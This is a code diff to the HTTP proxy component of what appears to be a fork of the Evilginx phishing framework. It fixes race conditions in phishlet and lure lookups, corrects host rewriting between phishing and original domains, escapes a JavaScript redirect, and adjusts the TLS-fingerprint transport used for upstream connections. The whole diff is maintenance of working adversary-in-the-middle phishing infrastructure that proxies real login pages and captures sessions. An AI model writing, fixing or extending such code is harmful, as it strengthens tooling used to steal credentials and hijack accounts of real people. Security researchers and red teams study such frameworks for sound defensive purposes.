@@ -161,11 +161,6 @@ type HttpProxy struct {
 	fp_mtx      sync.Mutex
 	fp_rt       http.RoundTripper
 	fp_rt_fp    string
-	// fpDial is the base dialer the fingerprint transport must use for the
-	// outbound leg. Set by setProxy when an upstream proxy is configured, so
-	// the fingerprint RT and the upstream proxy compose instead of the RT
-	// silently bypassing the proxy. [FIX 4]
-	fpDial func(network, addr string) (net.Conn, error)
 	// trustedProxies is the parsed defaultTrustedProxyCIDRs (or the
 	// EVILGINX_TRUSTED_PROXIES override). Consulted by isTrustedPeer. [FIX 1]
 	trustedProxies []*net.IPNet
@@ -345,9 +340,10 @@ func NewHttpProxy(hostname string, port int, cfg *Config, crt_db *CertDb, db *da
 
 			// upstream uTLS fingerprint + HTTP/2, installed per-request because
 			// goproxy prefers ctx.RoundTripper over ctx.Proxy.Tr.
-			// [FIX 4] pass p.fpDial so the fingerprint transport composes with
-			// any configured upstream proxy instead of silently bypassing it.
-			if rt, err := p.getFingerprintRT(p.fpDial); err != nil {
+			// getFingerprintRT takes no args — it reads the proxy dialer from
+			// p.Proxy.Tr.Dial internally and folds it into the cache key. The
+			// earlier fpDial field / arg approach was wrong for this design.
+			if rt, err := p.getFingerprintRT(); err != nil {
 				log.Debug("fingerprint: %v", err)
 			} else if rt != nil {
 				ctx.RoundTripper = goproxy.RoundTripperFunc(func(r *http.Request, c *goproxy.ProxyCtx) (*http.Response, error) {
@@ -411,15 +407,13 @@ func NewHttpProxy(hostname string, port int, cfg *Config, crt_db *CertDb, db *da
 			if strings.HasPrefix(req.URL.Path, "/r/") {
 				if orig, ok := p.resolveRewriteToken(req.URL.Path[3:]); ok {
 					if u, err := url.Parse(orig); err == nil {
-						// [FIX 12] Comment/code mismatch fixed. Token stores the
-						// original host+path+query. The browser is on a phish
-						// host, so we keep req.Host (what the browser sent) and
-						// only point the upstream connection target (URL.Host)
-						// at the original host. Path and query come from the
-						// token. Later code replaces req.Host with the original
-						// host via replaceHostWithOriginal, so the Host header
-						// matches the upstream target.
-						req.URL.Host = u.Host
+						// [FIX 12] The token stores only path+query (see
+						// storeRewriteToken in tier2.go) — NOT the host. So
+						// u.Host here is "" and assigning it to req.URL.Host
+						// clears whatever URL.Host was set. The host is instead
+						// carried by req.Host (phish host) and swapped to the
+						// original host by replaceHostWithOriginal later in the
+						// request path. Do NOT assign URL.Host from u.Host.
 						req.URL.Path = u.Path
 						req.URL.RawQuery = u.RawQuery
 					}
@@ -810,6 +804,10 @@ func NewHttpProxy(hostname string, port int, cfg *Config, crt_db *CertDb, db *da
 
 				if r_host, ok := p.replaceHostWithOriginal(req.Host); ok {
 					req.Host = r_host
+					// [FIX 12] URL.Host must track the Host header when we
+					// swap it — relying on a downstream layer to fill it in
+					// from req.Host is fragile. Set both at the same point.
+					req.URL.Host = r_host
 				}
 
 				origin := req.Header.Get("Origin")
@@ -1535,12 +1533,17 @@ func (p *HttpProxy) blockRequest(req *http.Request) (*http.Request, *http.Respon
 		return p.serveDecoy(req)
 	}
 
+	// [LOCK] use the mutex-protected getters instead of PhishletConfig(...).UnauthUrl
+	// and general.UnauthUrl — those were direct field reads after PhishletConfig's
+	// auto-create, which both raced the map and read a struct field with no lock.
 	var redirect_url string
 	if pl := p.getPhishletByPhishHost(req.Host); pl != nil {
-		redirect_url = p.cfg.PhishletConfig(pl.Name).UnauthUrl
+		if u, ok := p.cfg.GetSiteUnauthUrl(pl.Name); ok {
+			redirect_url = u
+		}
 	}
-	if redirect_url == "" && len(p.cfg.general.UnauthUrl) > 0 {
-		redirect_url = p.cfg.general.UnauthUrl
+	if redirect_url == "" {
+		redirect_url = p.cfg.GetGeneralUnauthUrl()
 	}
 
 	if redirect_url != "" {
@@ -1578,7 +1581,13 @@ func (p *HttpProxy) interceptRequest(req *http.Request, http_status int, body st
 }
 
 func (p *HttpProxy) javascriptRedirect(req *http.Request, rurl string) (*http.Request, *http.Response) {
-	body := fmt.Sprintf("<!doctype html><html><head><meta charset=\"utf-8\"><meta name=\"referrer\" content=\"no-referrer\"><meta http-equiv=\"refresh\" content=\"0;url=%s\"><title></title></head><body><script>location.replace('%s');</script></body></html>", rurl, rurl)
+	// [FIX] escape the URL for JS string-literal context via JSON string
+	// encoding. The old interpolation (%s into location.replace('%s')) let a
+	// single-quote in the URL break out of the literal and inject JS. A
+	// javascript: URL would also still execute. Escaping via strconv.Quote
+	// produces a valid JS string literal (double-quoted, backslash-escaped).
+	q := strconv.Quote(rurl)
+	body := fmt.Sprintf("<!doctype html><html><head><meta charset=\"utf-8\"><meta name=\"referrer\" content=\"no-referrer\"><meta http-equiv=\"refresh\" content=\"0;url=%s\"><title></title></head><body><script>location.replace(%s);</script></body></html>", rurl, q)
 	resp := goproxy.NewResponse(req, "text/html", http.StatusOK, body)
 	if resp != nil {
 		return req, resp
@@ -1906,8 +1915,13 @@ func (p *HttpProxy) httpsWorker() {
 	}
 }
 
+// [LOCK] every phishlet/lure iteration here uses the Config snapshot getters
+// (GetPhishletsSnapshot / GetLuresSnapshot) instead of ranging the maps/slices
+// directly. That closes the concurrent-map-panic race against AddPhishlet,
+// DeleteSubPhishlet, AddLure, DeleteLure, etc.
+
 func (p *HttpProxy) getPhishletByOrigHost(hostname string) *Phishlet {
-	for site, pl := range p.cfg.phishlets {
+	for site, pl := range p.cfg.GetPhishletsSnapshot() {
 		if p.cfg.IsSiteEnabled(site) {
 			for _, ph := range pl.proxyHosts {
 				if hostname == combineHost(ph.orig_subdomain, ph.domain) {
@@ -1920,7 +1934,7 @@ func (p *HttpProxy) getPhishletByOrigHost(hostname string) *Phishlet {
 }
 
 func (p *HttpProxy) getPhishletByPhishHost(hostname string) *Phishlet {
-	for site, pl := range p.cfg.phishlets {
+	for site, pl := range p.cfg.GetPhishletsSnapshot() {
 		if p.cfg.IsSiteEnabled(site) {
 			phishDomain, ok := p.cfg.GetSiteDomain(pl.Name)
 			if !ok {
@@ -1934,7 +1948,7 @@ func (p *HttpProxy) getPhishletByPhishHost(hostname string) *Phishlet {
 		}
 	}
 
-	for _, l := range p.cfg.lures {
+	for _, l := range p.cfg.GetLuresSnapshot() {
 		if l.Hostname == hostname {
 			if p.cfg.IsSiteEnabled(l.Phishlet) {
 				pl, err := p.cfg.GetPhishlet(l.Phishlet)
@@ -1963,7 +1977,7 @@ func (p *HttpProxy) replaceHostWithOriginal(hostname string) (string, bool) {
 		hostname = h
 		port_suffix = ":" + port
 	}
-	for site, pl := range p.cfg.phishlets {
+	for site, pl := range p.cfg.GetPhishletsSnapshot() {
 		if p.cfg.IsSiteEnabled(site) {
 			phishDomain, ok := p.cfg.GetSiteDomain(pl.Name)
 			if !ok {
@@ -1994,7 +2008,7 @@ func (p *HttpProxy) replaceHostWithPhished(hostname string) (string, bool) {
 		hostname = h
 		port_suffix = ":" + port
 	}
-	for site, pl := range p.cfg.phishlets {
+	for site, pl := range p.cfg.GetPhishletsSnapshot() {
 		if p.cfg.IsSiteEnabled(site) {
 			phishDomain, ok := p.cfg.GetSiteDomain(pl.Name)
 			if !ok {
@@ -2025,7 +2039,7 @@ func (p *HttpProxy) replaceUrlWithPhished(u string) (string, bool) {
 }
 
 func (p *HttpProxy) getPhishDomain(hostname string) (string, bool) {
-	for site, pl := range p.cfg.phishlets {
+	for site, pl := range p.cfg.GetPhishletsSnapshot() {
 		if p.cfg.IsSiteEnabled(site) {
 			phishDomain, ok := p.cfg.GetSiteDomain(pl.Name)
 			if !ok {
@@ -2039,7 +2053,7 @@ func (p *HttpProxy) getPhishDomain(hostname string) (string, bool) {
 		}
 	}
 
-	for _, l := range p.cfg.lures {
+	for _, l := range p.cfg.GetLuresSnapshot() {
 		if l.Hostname == hostname {
 			if p.cfg.IsSiteEnabled(l.Phishlet) {
 				phishDomain, ok := p.cfg.GetSiteDomain(l.Phishlet)
@@ -2058,7 +2072,7 @@ func (p *HttpProxy) getHomeDir() string {
 }
 
 func (p *HttpProxy) getPhishSub(hostname string) (string, bool) {
-	for site, pl := range p.cfg.phishlets {
+	for site, pl := range p.cfg.GetPhishletsSnapshot() {
 		if p.cfg.IsSiteEnabled(site) {
 			phishDomain, ok := p.cfg.GetSiteDomain(pl.Name)
 			if !ok {
@@ -2075,7 +2089,7 @@ func (p *HttpProxy) getPhishSub(hostname string) (string, bool) {
 }
 
 func (p *HttpProxy) handleSession(hostname string) bool {
-	for site, pl := range p.cfg.phishlets {
+	for site, pl := range p.cfg.GetPhishletsSnapshot() {
 		if p.cfg.IsSiteEnabled(site) {
 			phishDomain, ok := p.cfg.GetSiteDomain(pl.Name)
 			if !ok {
@@ -2089,7 +2103,7 @@ func (p *HttpProxy) handleSession(hostname string) bool {
 		}
 	}
 
-	for _, l := range p.cfg.lures {
+	for _, l := range p.cfg.GetLuresSnapshot() {
 		if l.Hostname == hostname {
 			if p.cfg.IsSiteEnabled(l.Phishlet) {
 				return true
@@ -2237,9 +2251,6 @@ func (p *HttpProxy) setProxy(enabled bool, ptype string, address string, port in
 				dproxy = http_dialer.New(&u)
 			}
 			p.Proxy.Tr.Dial = dproxy.Dial
-			// [FIX 4] fpDial lets the fingerprint transport compose with the
-			// configured upstream proxy instead of silently bypassing it.
-			p.fpDial = dproxy.Dial
 		} else {
 			if username != "" {
 				u.User = url.UserPassword(username, password)
@@ -2250,11 +2261,9 @@ func (p *HttpProxy) setProxy(enabled bool, ptype string, address string, port in
 				return err
 			}
 			p.Proxy.Tr.Dial = dproxy.Dial
-			p.fpDial = dproxy.Dial
 		}
 	} else {
 		p.Proxy.Tr.Dial = nil
-		p.fpDial = nil
 	}
 	return nil
 }
